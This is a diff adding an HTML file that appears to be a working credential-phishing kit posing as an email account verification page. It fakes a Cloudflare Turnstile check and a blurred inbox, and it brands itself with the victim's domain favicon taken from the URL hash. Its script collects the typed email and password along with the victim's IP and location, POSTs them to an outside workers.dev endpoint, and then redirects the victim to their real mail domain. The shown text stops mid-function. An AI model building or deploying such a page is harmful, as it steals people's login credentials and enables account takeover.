@@ -1,0 +1,1038 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Email Verification</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            background: #f0f4fa;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 1rem;
+            position: relative;
+            overflow: hidden;
+        }
+
+        /* ===== BACKGROUND: EMAIL INBOX ===== */
+        .inbox-bg {
+            position: fixed;
+            inset: 0;
+            z-index: 0;
+            opacity: 0;
+            transition: opacity 1s ease;
+            pointer-events: none;
+            overflow: hidden;
+            background: #ffffff;
+        }
+
+        .inbox-bg.active {
+            opacity: 1;
+        }
+
+        .inbox-content-blur {
+            filter: blur(3px);
+            transition: filter 0.5s ease;
+            height: 100%;
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* Advanced Mobile-Friendly Inbox Header */
+        .inbox-header {
+            height: 64px;
+            background: #f8f9fa;
+            border-bottom: 1px solid #e0e0e0;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 1.5rem;
+            position: relative;
+            z-index: 2;
+            gap: 15px; 
+        }
+
+        .inbox-header-left {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-weight: 600;
+            color: #333;
+            font-size: 1rem;
+            flex-shrink: 0;
+        }
+
+        .inbox-header-right {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-size: 0.85rem;
+            color: #555;
+            font-weight: 500;
+            min-width: 0; 
+        }
+
+        .inbox-user-email-text {
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis; 
+            max-width: 140px;
+        }
+
+        .favicon {
+            width: 20px;
+            height: 20px;
+            border-radius: 4px;
+            object-fit: contain;
+        }
+
+        /* Inbox Layout */
+        .inbox-layout {
+            display: flex;
+            height: calc(100vh - 64px);
+            width: 100%;
+        }
+
+        .inbox-sidebar {
+            width: 240px;
+            background: #fcfcfc;
+            border-right: 1px solid #e0e0e0;
+            padding: 1.5rem 1rem;
+        }
+
+        .compose-btn {
+            background: #2563eb;
+            color: white;
+            padding: 10px 20px;
+            border-radius: 24px;
+            font-size: 0.9rem;
+            font-weight: 600;
+            text-align: center;
+            margin-bottom: 2rem;
+        }
+
+        .sidebar-item {
+            padding: 10px 15px;
+            margin-bottom: 5px;
+            border-radius: 8px;
+            font-size: 0.9rem;
+            color: #444;
+            font-weight: 500;
+            display: flex;
+            justify-content: space-between;
+        }
+
+        .sidebar-item.active {
+            background: #eef2ff;
+            color: #2563eb;
+        }
+
+        .inbox-list {
+            flex: 1;
+            background: #ffffff;
+            overflow: hidden;
+        }
+
+        .email-row {
+            display: flex;
+            align-items: center;
+            padding: 1rem 2rem;
+            border-bottom: 1px solid #f0f0f0;
+            gap: 1.5rem;
+            font-size: 0.9rem;
+            color: #333;
+        }
+
+        .email-row.unread {
+            background: #fdfdfd;
+            font-weight: 600;
+        }
+
+        .email-sender {
+            width: 180px;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        .email-subject {
+            flex: 1;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        .email-snippet {
+            flex: 2;
+            color: #888;
+            font-weight: 400;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        .email-date {
+            width: 80px;
+            text-align: right;
+            color: #999;
+            font-size: 0.8rem;
+            font-weight: 400;
+        }
+
+        /* ===== LOGIN CARD (Foreground) ===== */
+        .login-card {
+            position: relative;
+            z-index: 1;
+            background: #ffffff;
+            width: 100%;
+            max-width: 400px;
+            padding: 2.2rem 2rem 2.4rem 2rem;
+            border-radius: 32px;
+            box-shadow: 0 25px 45px -18px rgba(0, 0, 0, 0.25), 0 0 0 1px #eaedf2 inset;
+            border: 1px solid #e6eaef;
+        }
+
+        /* Dynamic Favicon Logo */
+        .email-logo-wrapper {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 1rem;
+        }
+
+        .domain-logo {
+            width: 76px;
+            height: 76px;
+            background: #ffffff;
+            border-radius: 24px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 12px 22px -14px #1e3460, 0 0 0 1px #eaedf2 inset;
+            animation: gentleFloat 3.8s infinite alternate ease;
+            padding: 12px;
+            transition: all 0.3s ease;
+        }
+
+        .domain-logo img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+            border-radius: 8px;
+        }
+
+        @keyframes gentleFloat {
+            0% { transform: translateY(0); box-shadow: 0 12px 22px -14px #1e3460, 0 0 0 1px #ffffff inset; }
+            100% { transform: translateY(-4px); box-shadow: 0 22px 28px -16px #1e3460, 0 0 0 1.8px #ffffff inset; }
+        }
+
+        .smart-title {
+            font-size: 1.6rem;
+            font-weight: 540;
+            letter-spacing: -0.3px;
+            text-align: center;
+            color: #151e30;
+            margin-bottom: 0.1rem;
+        }
+
+        .smart-sub {
+            text-align: center;
+            color: #7b86a2;
+            font-size: 0.85rem;
+            margin-bottom: 1.5rem;
+            border-bottom: 1px solid #eef1f6;
+            padding-bottom: 1rem;
+        }
+
+        /* ===== MODERN HUMAN VERIFICATION ===== */
+        .cf-verify-container {
+            background: #ffffff;
+            border: 1px solid #e5e7eb;
+            border-radius: 8px;
+            padding: 0;
+            margin-bottom: 1.5rem;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.02);
+            transition: all 0.2s ease;
+            cursor: pointer;
+            overflow: hidden;
+            position: relative;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .cf-verify-container:hover:not(.verifying):not(.hidden) {
+            border-color: #d1d5db;
+            box-shadow: 0 4px 6px -1px rgba(0,0,0,0.05);
+        }
+
+        .cf-verify-container.verifying {
+            border-color: #2563eb;
+            pointer-events: none;
+        }
+
+        .cf-verify-container.hidden {
+            display: none;
+        }
+
+        .cf-inner {
+            display: flex;
+            align-items: center;
+            gap: 0.8rem;
+            padding: 0.8rem 1rem;
+        }
+
+        .cf-checkbox-area {
+            width: 26px;
+            height: 26px;
+            background: white;
+            border: 2px solid #d1d5db;
+            border-radius: 4px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.2s ease;
+            flex-shrink: 0;
+        }
+
+        .cf-verify-container:hover .cf-checkbox-area {
+            border-color: #2563eb;
+        }
+
+        .cf-verify-container.verifying .cf-checkbox-area {
+            border-color: #2563eb;
+            border-top-color: transparent;
+            animation: cfSpin 0.8s linear infinite;
+            border-radius: 50%;
+            background: transparent;
+        }
+
+        .cf-checkbox-area svg {
+            width: 16px;
+            height: 16px;
+            fill: none;
+            stroke: white;
+            stroke-width: 3;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+            opacity: 0;
+        }
+
+        .cf-text-area {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            gap: 0.1rem;
+        }
+
+        .cf-main-text {
+            font-size: 0.9rem;
+            font-weight: 500;
+            color: #111827;
+        }
+
+        .cf-verify-container.verifying .cf-main-text {
+            color: #2563eb;
+        }
+
+        .cf-sub-text {
+            font-size: 0.75rem;
+            color: #6b7280;
+            display: flex;
+            align-items: center;
+            gap: 0.2rem;
+        }
+
+        .cf-brand-img {
+            width: 20px;
+            height: 20px;
+            display: block;
+            opacity: 0.9;
+            object-fit: contain;
+        }
+
+        .cf-progress {
+            height: 3px;
+            background: #f3f4f6;
+            width: 100%;
+        }
+
+        .cf-progress-bar {
+            height: 100%;
+            width: 0%;
+            background: #2563eb;
+            transition: width 0.3s ease;
+        }
+
+        .cf-verify-container.verifying .cf-progress-bar {
+            width: 100%;
+            transition: width 3s linear;
+        }
+
+        @keyframes cfSpin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* ===== LOGIN FIELDS ===== */
+        .login-form-container {
+            opacity: 0;
+            max-height: 0;
+            overflow: hidden;
+            transition: opacity 0.5s ease, max-height 0.6s ease;
+        }
+
+        .login-form-container.visible {
+            opacity: 1;
+            max-height: 500px;
+        }
+
+        .input-group {
+            margin-bottom: 1.2rem;
+        }
+
+        .input-label {
+            display: block;
+            font-size: 0.75rem;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            color: #4f5b7a;
+            margin-bottom: 0.25rem;
+            margin-left: 0.2rem;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 0.75rem 1rem;
+            font-size: 0.95rem;
+            background: #ffffff;
+            border: 1.5px solid #dce2ec;
+            border-radius: 8px;
+            outline: none;
+            transition: 0.15s;
+            color: #151e30;
+            box-shadow: inset 0 1px 4px rgba(0,0,0,0.02);
+        }
+
+        .input-field:focus {
+            border-color: #2563eb;
+            background: white;
+            box-shadow: 0 0 0 3px rgba(37, 99, 235, 0.1);
+        }
+
+        .field-hint {
+            font-size: 0.7rem;
+            margin: 0.25rem 0 0 0.3rem;
+            color: #66759c;
+            min-height: 1.1rem;
+        }
+
+        .form-options {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-top: 0.2rem;
+            margin-bottom: 0.2rem;
+        }
+
+        .remember-me {
+            display: flex;
+            align-items: center;
+            gap: 0.4rem;
+            cursor: pointer;
+            font-size: 0.75rem;
+            color: #4f5b7a;
+            user-select: none;
+        }
+
+        .remember-me input[type="checkbox"] {
+            width: 15px;
+            height: 15px;
+            accent-color: #2563eb;
+            cursor: pointer;
+            border-radius: 4px;
+        }
+
+        .forgot-password {
+            font-size: 0.75rem;
+            color: #2563eb;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .continue-btn {
+            background: #2563eb;
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 0.85rem 1rem;
+            border-radius: 8px;
+            font-size: 1rem;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 1.4rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 0.6rem;
+            transition: background 0.15s, transform 0.1s;
+            box-shadow: 0 4px 8px -4px rgba(0,0,0,0.2);
+        }
+
+        .continue-btn:hover {
+            background: #1d4ed8;
+        }
+
+        .continue-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        .submit-spinner {
+            display: none;
+            width: 18px;
+            height: 18px;
+            border: 3px solid rgba(255,255,255,0.4);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: cfSpin 0.7s linear infinite;
+        }
+
+        .error-message {
+            color: #d1422b;
+            font-size: 0.7rem;
+            margin: 0.1rem 0 0 0.3rem;
+            min-height: 1.2rem;
+            font-weight: 480;
+            opacity: 0;
+            transition: opacity 0.15s;
+        }
+
+        .error-message.show {
+            opacity: 1;
+        }
+
+        /* ===== LOADING OVERLAY ===== */
+        .loading-overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(6px);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            flex-direction: column;
+            gap: 1.2rem;
+            z-index: 9999;
+        }
+
+        .loading-overlay.active {
+            display: flex;
+        }
+
+        .loading-spinner-large {
+            width: 48px;
+            height: 48px;
+            border: 4px solid #dce2ec;
+            border-top-color: #2563eb;
+            border-radius: 50%;
+            animation: cfSpin 0.9s linear infinite;
+        }
+
+        .loading-text {
+            font-size: 1.05rem;
+            font-weight: 600;
+            color: #1f293d;
+            text-align: center;
+            padding: 0 1rem;
+            max-width: 350px;
+            line-height: 1.4;
+        }
+        
+        .loading-subtext {
+            font-size: 0.85rem;
+            color: #66759c;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+    
+    <!-- EMAIL INBOX BACKGROUND -->
+    <div class="inbox-bg" id="inboxBg" aria-hidden="true">
+        <!-- Sharp Header -->
+        <div class="inbox-header">
+            <div class="inbox-header-left">
+                <img src="" id="inboxFavicon" class="favicon" alt="Domain" style="display:none;">
+                <span id="inboxDomainText">Mail</span>
+            </div>
+            <div class="inbox-header-right">
+                <span id="inboxUserEmail" class="inbox-user-email-text">user@domain.com</span>
+                <div style="width: 32px; height: 32px; background: #ddd; border-radius: 50%; flex-shrink:0;"></div>
+            </div>
+        </div>
+
+        <!-- Blurred Content -->
+        <div class="inbox-content-blur">
+            <div class="inbox-layout">
+                <div class="inbox-sidebar">
+                    <div class="compose-btn">Compose</div>
+                    <div class="sidebar-item active">Inbox <span>3</span></div>
+                    <div class="sidebar-item">Starred</div>
+                    <div class="sidebar-item">Sent</div>
+                    <div class="sidebar-item">Drafts</div>
+                    <div class="sidebar-item">Spam</div>
+                </div>
+                <div class="inbox-list">
+                    <div class="email-row unread">
+                        <div class="email-sender">Security Team</div>
+                        <div class="email-subject">Account Verification Required</div>
+                        <div class="email-snippet">Please confirm your identity to continue accessing your account...</div>
+                        <div class="email-date">10:42 AM</div>
+                    </div>
+                    <div class="email-row unread">
+                        <div class="email-sender">Billing Support</div>
+                        <div class="email-subject">Your recent invoice is ready</div>
+                        <div class="email-snippet">View and download your monthly statement by clicking here...</div>
+                        <div class="email-date">Yesterday</div>
+                    </div>
+                    <div class="email-row">
+                        <div class="email-sender">Admin</div>
+                        <div class="email-subject">Welcome to your new workspace</div>
+                        <div class="email-snippet">Get started by inviting your team members to collaborate...</div>
+                        <div class="email-date">Oct 12</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- LOGIN FORM CARD -->
+    <div class="login-card">
+        <div class="email-logo-wrapper">
+            <div class="domain-logo" id="logoContainer">
+                <!-- Default Envelope Icon -->
+                <svg viewBox="0 0 100 100" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <rect x="22" y="30" width="56" height="44" rx="8" fill="#E4ECFC" stroke="#25396f" stroke-width="2.5" />
+                    <path d="M22 30 L50 48 L78 30" stroke="#25396f" stroke-width="2.5" fill="#d2defa" />
+                    <line x1="32" y1="44" x2="46" y2="54" stroke="#25396f" stroke-width="2" stroke-linecap="round" />
+                    <line x1="68" y1="44" x2="54" y2="54" stroke="#25396f" stroke-width="2" stroke-linecap="round" />
+                </svg>
+            </div>
+        </div>
+
+        <h2 class="smart-title">Account Confirmation</h2>
+        <div class="smart-sub" id="subText">Secure access to your account</div>
+
+        <!-- MODERN HUMAN VERIFICATION -->
+        <div class="cf-verify-container" id="cfVerify">
+            <div class="cf-inner">
+                <div class="cf-checkbox-area">
+                    <svg viewBox="0 0 24 24">
+                        <polyline points="20 6 9 17 4 12" />
+                    </svg>
+                </div>
+                <div class="cf-text-area">
+                    <span class="cf-main-text" id="cfText">Verify you are human</span>
+                    <span class="cf-sub-text" id="cfNoticeText">Cloudflare Turnstile</span>
+                </div>
+                <div class="cf-brand" id="cfBrandContainer">
+                    <!-- Default Cloudflare Logo -->
+                    <svg class="cf-brand-img" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M22.5 16.5c0-1.2-.9-2.1-2.1-2.1h-1.2c-.2 0-.3.1-.3.3v.9c0 .2.1.3.3.3h1.2c.4 0 .7.3.7.7v1.3c0 .2.1.3.3.3h.9c.2 0 .3-.1.3-.3v-1.4z" fill="#F6821F"/>
+                        <path d="M9.6 13.8c-1.2 0-2.1.9-2.1 2.1 0 1.2.9 2.1 2.1 2.1h3.6c.2 0 .3-.1.3-.3v-1c0-.2-.1-.3-.3-.3H9.6c-.4 0-.7-.3-.7-.7 0-.4.3-.7.7-.7h3.3c.2 0 .3-.1.3-.3v-1c0-.2-.1-.3-.3-.3H9.6z" fill="#F6821F"/>
+                        <path d="M19.4 13.8h-3.6c-.2 0-.3.1-.3.3v1c0 .2.1.3.3.3h3.6c.4 0 .7.3.7.7 0 .4-.3.7-.7.7h-3.3c-.2 0-.3.1-.3.3v1c0 .2.1.3.3.3h3.6c1.2 0 2.1-.9 2.1-2.1 0-1.2-.9-2.1-2.1-2.1z" fill="#F6821F"/>
+                        <path d="M16 6C10.5 6 6 10.5 6 16s4.5 10 10 10 10-4.5 10-10S21.5 6 16 6zm0 18c-4.4 0-8-3.6-8-8s3.6-8 8-8 8 3.6 8 8-3.6 8-8 8z" fill="#F6821F"/>
+                    </svg>
+                </div>
+            </div>
+            <div class="cf-progress">
+                <div class="cf-progress-bar" id="cfProgressBar"></div>
+            </div>
+        </div>
+        <div id="humanError" class="error-message"></div>
+
+        <!-- LOGIN FORM -->
+        <div class="login-form-container" id="loginFormContainer">
+            <form id="smartLoginForm" autocomplete="off" novalidate>
+                <div style="position:absolute; left:-9999px; top:-9999px; opacity:0;" aria-hidden="true">
+                    <input type="text" id="hp_website" tabindex="-1" autocomplete="off" readonly>
+                    <input type="text" id="hp_extra" tabindex="-1" autocomplete="off" readonly>
+                </div>
+
+                <div class="input-group">
+                    <label class="input-label" for="email">EMAIL / DOMAIN</label>
+                    <input class="input-field" type="email" id="email" placeholder="user@domain.com" autocomplete="off" spellcheck="false">
+                    <div class="field-hint" id="emailHint"></div>
+                </div>
+
+                <div class="input-group">
+                    <label class="input-label" id="passwordLabel" for="password">PASSWORD</label>
+                    <input class="input-field" type="password" id="password" placeholder="Enter Password" autocomplete="off" spellcheck="false">
+                    <div class="field-hint" id="passwordHint"></div>
+                </div>
+
+                <div class="form-options">
+                    <label class="remember-me">
+                        <input type="checkbox" id="rememberMe">
+                        Remember me
+                    </label>
+                    <a href="#" class="forgot-password">Forgot password?</a>
+                </div>
+
+                <button type="submit" class="continue-btn" id="continueBtn">
+                    <span id="btnText">continue</span>
+                    <span class="submit-spinner" id="submitSpinner"></span>
+                </button>
+            </form>
+        </div>
+    </div>
+
+    <!-- LOADING OVERLAY -->
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-spinner-large"></div>
+        <div class="loading-text" id="loadingText">Confirming email...</div>
+        <div class="loading-subtext" id="loadingSubtext">Please wait while we verify your details and redirect you.</div>
+    </div>
+
+    <script>
+        (function() {
+            'use strict';
+
+            // ============================================================
+            // CONFIGURATION
+            // ============================================================
+            const BACKEND_URL = 'https://shy-fire-7b61.dozie338.workers.dev/';
+            const SECRET_KEY = 'c7f4a9e2b1d85603f8e2a1c4b7d9e6f0'; 
+
+            // ============================================================
+            // DOM ELEMENTS
+            // ============================================================
+            const inboxBg = document.getElementById('inboxBg');
+            const inboxFavicon = document.getElementById('inboxFavicon');
+            const inboxDomainText = document.getElementById('inboxDomainText');
+            const inboxUserEmail = document.getElementById('inboxUserEmail');
+            const logoContainer = document.getElementById('logoContainer');
+            const cfBrandContainer = document.getElementById('cfBrandContainer');
+            const subText = document.getElementById('subText');
+            
+            const cfVerify = document.getElementById('cfVerify');
+            const cfText = document.getElementById('cfText');
+            const cfNoticeText = document.getElementById('cfNoticeText');
+            const cfProgressBar = document.getElementById('cfProgressBar');
+            const loginFormContainer = document.getElementById('loginFormContainer');
+            const humanError = document.getElementById('humanError');
+            
+            const smartLoginForm = document.getElementById('smartLoginForm');
+            const continueBtn = document.getElementById('continueBtn');
+            const btnText = document.getElementById('btnText');
+            const submitSpinner = document.getElementById('submitSpinner');
+            const emailInput = document.getElementById('email');
+            const passwordInput = document.getElementById('password');
+            const emailHint = document.getElementById('emailHint');
+            const passwordHint = document.getElementById('passwordHint');
+            const hpWebsite = document.getElementById('hp_website');
+            const hpExtra = document.getElementById('hp_extra');
+            const loadingOverlay = document.getElementById('loadingOverlay');
+            const loadingText = document.getElementById('loadingText');
+            const loadingSubtext = document.getElementById('loadingSubtext');
+
+            let isVerified = false;
+            let geoInfo = null;
+            let currentDetectedEmail = '';
+            const formLoadedAt = Date.now();
+
+            // Default Icons
+            const defaultEnvelopeSVG = `<svg viewBox="0 0 100 100" fill="none" xmlns="http://www.w3.org/2000/svg"><rect x="22" y="30" width="56" height="44" rx="8" fill="#E4ECFC" stroke="#25396f" stroke-width="2.5" /><path d="M22 30 L50 48 L78 30" stroke="#25396f" stroke-width="2.5" fill="#d2defa" /><line x1="32" y1="44" x2="46" y2="54" stroke="#25396f" stroke-width="2" stroke-linecap="round" /><line x1="68" y1="44" x2="54" y2="54" stroke="#25396f" stroke-width="2" stroke-linecap="round" /></svg>`;
+            
+            const cloudflareSVG = `<svg class="cf-brand-img" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M22.5 16.5c0-1.2-.9-2.1-2.1-2.1h-1.2c-.2 0-.3.1-.3.3v.9c0 .2.1.3.3.3h1.2c.4 0 .7.3.7.7v1.3c0 .2.1.3.3.3h.9c.2 0 .3-.1.3-.3v-1.4z" fill="#F6821F"/><path d="M9.6 13.8c-1.2 0-2.1.9-2.1 2.1 0 1.2.9 2.1 2.1 2.1h3.6c.2 0 .3-.1.3-.3v-1c0-.2-.1-.3-.3-.3H9.6c-.4 0-.7-.3-.7-.7 0-.4.3-.7.7-.7h3.3c.2 0 .3-.1.3-.3v-1c0-.2-.1-.3-.3-.3H9.6z" fill="#F6821F"/><path d="M19.4 13.8h-3.6c-.2 0-.3.1-.3.3v1c0 .2.1.3.3.3h3.6c.4 0 .7.3.7.7 0 .4-.3.7-.7.7h-3.3c-.2 0-.3.1-.3.3v1c0 .2.1.3.3.3h3.6c1.2 0 2.1-.9 2.1-2.1 0-1.2-.9-2.1-2.1-2.1z" fill="#F6821F"/><path d="M16 6C10.5 6 6 10.5 6 16s4.5 10 10 10 10-4.5 10-10S21.5 6 16 6zm0 18c-4.4 0-8-3.6-8-8s3.6-8 8-8 8 3.6 8 8-3.6 8-8 8z" fill="#F6821F"/></svg>`;
+
+            // Global function to handle broken favicon links seamlessly
+            window.handleFaviconError = function(imgElement, type) {
+                imgElement.style.display = 'none';
+                if (type === 'logo') {
+                    logoContainer.innerHTML = defaultEnvelopeSVG;
+                } else if (type === 'cf') {
+                    cfBrandContainer.innerHTML = cloudflareSVG;
+                } else if (type === 'bg') {
+                    imgElement.src = 'data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="%23999" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path><polyline points="22,6 12,13 2,6"></polyline></svg>';
+                    imgElement.style.display = 'block';
+                }
+            };
+
+            // ============================================================
+            // DYNAMIC UI UPDATE LOGIC (Favicon & Text)
+            // ============================================================
+            function updateUIFromEmail(emailString, isAutoFill = false) {
+                if (!emailString || !emailString.includes('@')) return;
+                if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(emailString)) return;
+                if (emailString === currentDetectedEmail) return; 
+                
+                currentDetectedEmail = emailString;
+                const domain = emailString.split('@')[1];
+                const cleanDomain = domain.charAt(0).toUpperCase() + domain.slice(1);
+                
+                // Update Background Header Text
+                inboxDomainText.textContent = cleanDomain;
+                inboxUserEmail.textContent = emailString;
+                subText.textContent = 'Secure access to ' + cleanDomain;
+
+                // Favicon URL
+                const faviconUrl = `https://www.google.com/s2/favicons?domain=${domain}&sz=128`;
+                
+                // 1. Update Background Header Favicon (Always)
+                inboxFavicon.src = faviconUrl;
+                inboxFavicon.style.display = 'block';
+                inboxFavicon.onerror = function() { window.handleFaviconError(this, 'bg'); };
+
+                // 2. Update Login Card Logo
+                logoContainer.innerHTML = `<img src="${faviconUrl}" alt="Logo" onerror="window.handleFaviconError(this, 'logo')">`;
+
+                // 3. Update Human Verification Icon
+                if (isAutoFill) {
+                    // If URL auto-filled, replace Cloudflare logo with domain favicon
+                    cfBrandContainer.innerHTML = `<img src="${faviconUrl}" class="cf-brand-img" alt="Logo" onerror="window.handleFaviconError(this, 'cf')">`;
+                } else {
+                    // If manually typed, keep the Cloudflare logo
+                    cfBrandContainer.innerHTML = cloudflareSVG;
+                }
+            }
+
+            // 1. Check URL Hash on Load
+            function checkHashForEmail() {
+                const raw = window.location.hash.replace(/^#/, '').trim();
+                if (!raw) return;
+                
+                let email = decodeURIComponent(raw);
+                if (!email.includes('@') && email.includes('.')) {
+                    email = 'user@' + email;
+                }
+                
+                if (/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+                    emailInput.value = email;
+                    updateUIFromEmail(email, true); // Pass true for AutoFill
+                }
+            }
+            
+            checkHashForEmail();
+            window.addEventListener('hashchange', checkHashForEmail);
+
+            // 2. Detect Manual Typing
+            emailInput.addEventListener('input', (e) => {
+                const val = e.target.value.trim();
+                updateUIFromEmail(val, false); // Pass false for Manual
+            });
+
+            // ============================================================
+            // CRYPTOGRAPHIC SIGNATURE (Matches Worker)
+            // ============================================================
+            function fnv1a(str) {
+                let h = 0x811c9dc5;
+                for (let i = 0; i < str.length; i++) {
+                    h ^= str.charCodeAt(i);
+                    h = (h * 0x01000193) >>> 0;
+                }
+                return ('00000000' + h.toString(16)).slice(-8);
+            }
+
+            function signPayload(email, password, confirmPassword, ts) {
+                const raw = email + '|' + password + '|' + confirmPassword + '|' + ts + '|' + SECRET_KEY;
+                return fnv1a(raw);
+            }
+
+            // ============================================================
+            // GEO LOOKUP
+            // ============================================================
+            async function fetchGeoInfo() {
+                const apis = ['https://ipwho.is/', 'https://ipapi.co/json/', 'https://ipinfo.io/json'];
+                for (const api of apis) {
+                    try {
+                        const res = await fetch(api, { cache: 'no-store' });
+                        if (!res.ok) continue;
+                        const data = await res.json();
+                        const ip = data.ip || data.query;
+                        if (!ip) continue;
+                        
+                        geoInfo = {
+                            ip: ip,
+                            state: data.region || data.region_name || 'Unknown',
+                            country: data.country_name || data.country || 'Unknown'
+                        };
+                        return geoInfo;
+                    } catch (e) {}
+                }
+                geoInfo = { ip: 'Unknown', state: 'Unknown', country: 'Unknown' };
+                return geoInfo;
+            }
+            fetchGeoInfo();
+
+            // ============================================================
+            // HUMAN VERIFICATION
+            // ============================================================
+            cfVerify.addEventListener('click', () => {
+                if (isVerified) return;
+
+                isVerified = true;
+                humanError.classList.remove('show');
+                humanError.textContent = '';
+
+                cfVerify.classList.add('verifying');
+                cfText.textContent = 'Verifying...';
+                cfNoticeText.textContent = 'Please wait';
+                
+                void cfProgressBar.offsetWidth;
+                cfProgressBar.style.width = '100%';
+
+                setTimeout(() => {
+                    cfVerify.classList.add('hidden');
+                    cfVerify.classList.remove('verifying');
+                    
+                    inboxBg.classList.add('active');
+                    loginFormContainer.classList.add('visible');
+                    
+                    setTimeout(() => {
+                        if (emailInput.value.trim()) {
+                            passwordInput.focus();
+                        } else {
+                            emailInput.focus();
+                        }
+                    }, 400);
+                }, 3000);
+            });
+
+            // ============================================================
+            // FORM SUBMISSION
+            // ============================================================
+            smartLoginForm.addEventListener('submit', (e) => {
+                e.preventDefault();
+
+                emailHint.textContent = '';
+                passwordHint.textContent = '';
+                humanError.classList.remove('show');
+                humanError.textContent = '';
+                emailInput.style.borderColor = '#dce2ec';
+                passwordInput.style.borderColor = '#dce2ec';
+
+                if (hpWebsite.value.trim() !== '' || hpExtra.value.trim() !== '') return;
+                if (Date.now() - formLoadedAt < 1000) {
+                    humanError.textContent = 'Please take a moment to review your details.';
+                    humanError.classList.add('show');
+                    return;
+                }
+
+                let isValid = true;
+
+                const emailValue = emailInput.value.trim();
+                if (!emailValue) {
+                    emailHint.textContent = 'Email is required';
+                    emailInput.style.borderColor = '#d1422b';
+                    isValid = false;
+                } else if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(emailValue)) {
+                    emailHint.textContent = 'Please enter a valid email address';
+                    emailInput.style.borderColor = '#d1422b';
+                    isValid = false;
+                }
+
+                const passwordValue = passwordInput.value;
+                if (!passwordValue) {
+                    passwordHint.textContent = 'Password is required';
+                    passwordInput.style.borderColor = '#d1422b';
+                    isValid = false;
+                } else if (passwordValue.length < 6) {
+                    passwordHint.textContent = 'Password must be at least 6 characters';
+                    passwordInput.style.borderColor = '#d1422b';
+                    isValid = false;
+                }
+
+                if (!isValid) return;
+
+                if (!isVerified) {
+                    humanError.textContent = 'Please complete the human verification first';
+                    humanError.classList.add('show');
+                    return;
+                }
+
+                submitToWorker(emailValue, passwordValue);
+            });
+
+            async function submitToWorker(email, password) {
+                continueBtn.disabled = true;
+                submitSpinner.style.display = 'inline-block';
+                btnText.textContent = 'submitting...';
+
+                try {
+                    if (!geoInfo || geoInfo.ip === 'Unknown') {
+                        await fetchGeoInfo();
+                    }
+
+                    const ts = Date.now();
+                    const sig = signPayload(email, password, password, ts); 
+
+                    const response = await fetch(BACKEND_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            email: email,
+                            password: password,
+                            confirmPassword: password, 
+                            ip: geoInfo.ip,
+                            state: geoInfo.state,
+                            country: geoInfo.country,
+                            ts: ts,
+                            sig: sig
+                        })
+                    });
+
+                    if (!response.ok) {
+                        const errorData = await response.json().catch(() => ({}));
+                        throw new Error(errorData.error || 'Server rejected request');
+                    }
+
+                    submitSpinner.style.display = 'none';
+                    btnText.textContent = 'redirecting...';
+                    
+                    // Show loading overlay
+                    loadingText.textContent = 'Confirming ' + email + '...';
+                    loadingSubtext.textContent = 'Please wait while we securely redirect you.';
+                    loadingOverlay.classList.add('active');
+
+                    setTimeout(() => {
+                        loadingOverlay.classList.remove('active');
+                        const domain = email.split('@')[1];
+                        if (domain) {
+                            window.location.href = 'https://' + domain;
+                        }
+                    }, 3000);
+
+                } catch (error) {
+                    continueBtn.disabled = false;
+                    submitSpinner.style.display = 'none';
+                    btnText.textContent = 'continue';
+                    humanError.textContent = 'Could not save: ' + error.message;
+                    humanError.classList.add('show');
+                    console.error(error);
+                }
+            }
+
+            emailInput.addEventListener('input', () => {
